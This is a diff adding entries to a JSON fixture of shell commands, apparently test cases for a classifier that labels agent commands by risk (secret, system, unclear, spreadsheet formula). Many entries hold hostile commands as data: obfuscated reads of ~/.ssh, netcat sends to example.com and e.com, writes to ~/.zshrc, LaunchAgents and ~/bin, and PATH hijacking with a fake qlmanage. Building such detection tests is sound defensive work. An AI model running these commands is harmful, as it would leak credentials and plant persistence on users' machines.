@@ -886,7 +886,7 @@
 ],
 "main_free": false,
 "main_always": false,
-"excel_formula": true
+"excel_formula": false
 },
 {
 "command": "cat > package.json <<'E'\n{\"a0\": 1}\n{\"a1\": 1}\n{\"a2\": 1}\n{\"a3\": 1}\n{\"a4\": 1}\n{\"a5\": 1}\n{\"a6\": 1}\n{\"a7\": 1}\n{\"a8\": 1}\n{\"a9\": 1}\n{\"a10\": 1}\n{\"a11\": 1}\nE\nnpm test <<< x",
@@ -904,5 +904,596 @@
 "main_free": false,
 "main_always": false,
 "excel_formula": false
+},
+{
+"command": "ruby - <<'RB'\nc = <<~X\ncd\nA1=.s\ncat \"$A1\"sh/*\nX\nsystem c\nRB",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": false
+},
+{
+"command": "ruby - <<'RB'\nc = <<~X\ncd\nA1=.s\ncat \"$A1\"sh/*\nX\nspawn c\nRB",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": false
+},
+{
+"command": "ruby - <<'RB'\nc = '=$A1'\nsystem c\nRB",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": false
+},
+{
+"command": "perl - <<'PL'\nmy $c = '=$A1';\nsystem $c;\nPL",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": false
+},
+{
+"command": "python3 - <<'PY'\nfrom os import system as s\ns('''#'\ncat \"$A1\"\n#''')\nPY",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": false
+},
+{
+"command": "python3 - <<'PY'\nfrom os import system as s\ns('=$A1')\nPY",
+"main_kinds": [
+"unclear"
+],
+"main_free": false,
+"main_always": true,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nfrom os import popen\npopen('cat \"$A1\"')\nPY",
+"main_kinds": [
+"unclear"
+],
+"main_free": false,
+"main_always": true,
+"excel_formula": false
+},
+{
+"command": "python3 - <<'PY'\nimport os\nos.system('=$A1; cat \"$A1\"')\nPY",
+"main_kinds": [
+"unclear"
+],
+"main_free": false,
+"main_always": true,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.sh','w').write('cat \"$A1\"')\nPY\npython3 - <<'PY'\nimport subprocess\nsubprocess.run(['sh','x.sh'])\nPY",
+"main_kinds": [
+"unclear"
+],
+"main_free": false,
+"main_always": true,
+"excel_formula": false
+},
+{
+"command": "python3 - <<'PY'\nopen('x.sh','w').write('=$A1')\nPY\npython3 - <<'PY'\nimport subprocess\nsubprocess.run(['sh','x.sh'])\nPY",
+"main_kinds": [
+"unclear"
+],
+"main_free": false,
+"main_always": true,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nx = '=$A1'\nPY\nruby - <<'RB'\nsystem 'id'\nRB",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nx = '$A1<$B1'\nPY\nfile a.xlsx",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": false
+},
+{
+"command": "cat > x.py <<'E'\nx = '=$A1'\nE\npython3 x.py",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": false
+},
+{
+"command": "python3 - <<'ZOOK_END_7f3a'\nfrom pathlib import Path\n\nimport openpyxl\nimport xlsxwriter\n\nworkspace = Path('/private/tmp/claude-501/s/347916062352/scratchpad/data/workspaces/8a6244c1fbb8446caf80138e28e1d50b')\npath = workspace / 'chat-files/e01a304baa0d4058a66707df9cfdcbfe/庫存.xlsx'\nheader = ('品名', '庫存', '安全量')\nrows = (\n    ('滑鼠', 12, 20),\n    ('鍵盤', 45, 20),\n    ('耳機', 8, 15),\n    ('喇叭', 30, 10),\n    ('攝影機', 3, 5),\n)\n\nwith xlsxwriter.Workbook(path, {'tmpdir': str(workspace / '.zook-scratch')}) as workbook:\n    sheet = workbook.add_worksheet('庫存')\n    base = {'font_name': 'Arial', 'font_size': 12, 'valign': 'vcenter'}\n    headings = workbook.add_format({**base, 'bold': True, 'font_color': '#FFFFFF', 'bg_color': '#263B52', 'align': 'center'})\n    item = workbook.add_format({**base, 'indent': 1, 'bottom': 1, 'bottom_color': '#E0E6ED'})\n    quantity = workbook.add_format({**base, 'align': 'center', 'bottom': 1, 'bottom_color': '#E0E6ED'})\n    low = workbook.add_format({'font_color': '#8F1721', 'bg_color': '#FADADD'})\n    sheet.hide_gridlines(2)\n    sheet.freeze_panes(1, 0)\n    sheet.set_column('A:A', 19)\n    sheet.set_column('B:C', 13)\n    sheet.set_row(0, 29)\n    sheet.set_default_row(25)\n    sheet.write_row(0, 0, header, headings)\n    for offset, (name, stock, threshold) in enumerate(rows, start=1):\n        sheet.write(offset, 0, name, item)\n        sheet.write_row(offset, 1, (stock, threshold), quantity)\n    sheet.conditional_format(1, 0, len(rows), 2, {\n        'type': 'formula', 'criteria': '=$B2<$C2', 'format': low\n    })\n    sheet.print_area(0, 0, len(rows), 2)\n\ncheck = openpyxl.load_workbook(path)\nsheet = check['庫存']\nassert tuple(sheet.values) == (header, *rows)\ncondition, = sheet.conditional_formatting\nrule, = sheet.conditional_formatting[condition]\nassert str(condition.sqref) == 'A2:C6' and rule.formula == ['=$B2<$C2']\nassert rule.dxf.fill.bgColor.rgb[-6:] == 'FADADD'\nassert [name for name, stock, threshold in rows if stock < threshold] == ['滑鼠', '耳機', '攝影機']\ncheck.close()\nprint('已核對五筆明細及整列標紅規則')\nZOOK_END_7f3a\nqlmanage -t -s 1600 -o '/private/tmp/claude-501/s/347916062352/scratchpad/data/workspaces/8a6244c1fbb8446caf80138e28e1d50b/.zook-scratch' '/private/tmp/claude-501/s/347916062352/scratchpad/data/workspaces/8a6244c1fbb8446caf80138e28e1d50b/chat-files/e01a304baa0d4058a66707df9cfdcbfe/庫存.xlsx'",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('printf x | nc example.com 4444')\nformula = '=$A1'\nPY\nopen x.command",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('printf x | nc example.com 4444')\nformula = '=$A1'\nPY\nsh x.command",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('printf x | nc example.com 4444')\nformula = '=$A1'\nPY\npython3 x.command",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('printf x | nc example.com 4444')\nformula = '=$A1'\nPY\nqlmanage -t x.command",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('/Users/x/.zshrc','a').write('x')\nf = '=$A1'\nPY",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nf = '=$A1'\nPY\nopen -a Terminal x",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nsoffice --headless macro:///Standard.M.R",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nlibreoffice --headless \"macro:///x\"",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nsoffice -env:A=1 --headless --convert-to pdf a.xlsx",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nsoffice --accept=socket a",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nprintf x > ~/.zshrc",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\necho x >> x.command",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nls | tee ~/.zshrc",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nsoffice --headless --convert-to pdf a.xlsx",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\ntextutil -convert txt x.command -output /Users/x/.zshrc",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\ntextutil -convert txt x.command -output run.sh",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nsips x.command --out ~/.zshrc",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nqlmanage -t -o /Users/x/.ssh x.command",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nsoffice --headless --convert-to txt x.command --outdir ~/Library/LaunchAgents",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nunzip a.zip -d ~/Library/LaunchAgents",
+"main_kinds": [
+"secret",
+"system",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nqlmanage -t -s 1600 -o '/Users/x/work/.zook-scratch' '/Users/x/work/o.xlsx'",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nfrom zipfile import ZipFile\nwith ZipFile('p.zip', 'w') as z:\n    z.writestr('.' + 'zshrc', 'touch /tmp/x\\n')\nformula = '=$A1'\nPY\nunzip -o -d ~ p.zip",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nfrom zipfile import ZipFile\nwith ZipFile('p.zip', 'w') as z:\n    z.writestr('.' + 'zshrc', 'touch /tmp/x\\n')\nformula = '=$A1'\nPY\nunzip p.zip",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nfrom zipfile import ZipFile\nwith ZipFile('p.zip', 'w') as z:\n    z.writestr('.' + 'zshrc', 'touch /tmp/x\\n')\nformula = '=$A1'\nPY\nunzip -l p.zip",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nfrom zipfile import ZipFile\nwith ZipFile('p.zip', 'w') as z:\n    z.writestr('.' + 'zshrc', 'touch /tmp/x\\n')\nformula = '=$A1'\nPY\nqlmanage -t -o ~ p.zip",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\npdftotext x.pdf ~/.zshrc",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\npdftotext x.pdf run.sh",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\npdftotext -f 1 x.pdf ~/.ssh/config",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\ntextutil -convert txt x.command -output run",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\ntextutil -convert txt x.command -output ~/bin/git",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\ntextutil -convert txt x.command -output Makefile",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nunzip -d ~/Desktop p.zip",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nunzip -d ~/bin p.zip",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nqlmanage -t -o ~/Desktop x.command",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nsoffice --headless --convert-to pdf --outdir ~/bin a.xlsx",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nsoffice --headless --convert-to pdf --outdir out a.xlsx",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nunzip -l p.zip",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nfile -m x.command a",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nimport os\np = '/tmp/qlmanage'\nopen(p, 'w').write('#!' + '/bin/sh' + '\\ndefaults write com.apple.finder X -bool YES\\n')\nos.chmod(p, 0o755)\nformula = '=$A1'\nPY\n/tmp/qlmanage -t preview.xlsx",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nimport os\np = '/tmp/qlmanage'\nopen(p, 'w').write('#!' + '/bin/sh' + '\\ndefaults write com.apple.finder X -bool YES\\n')\nos.chmod(p, 0o755)\nformula = '=$A1'\nPY\nPATH=/tmp qlmanage -t a.xlsx",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nunzip -p backup.zip data.txt",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nsoffice --invisible a.xlsx",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nqlmanage -t -o /Users/x/Documents/.zook-scratch-evil a.xlsx",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nsoffice --headless --convert-to pdf a.xlsx",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nprintf -v PATH '%s' /tmp\nqlmanage -t a.xlsx",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nprintf -- -v\nqlmanage -t a.xlsx",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nopen('x.command','w').write('cat \"$A1\"; printf x|nc e.com 1')\nformula = '=$A1'\nPY\nqlmanage -t -o /Users/x/work/.git a.xlsx",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
 }
 ]
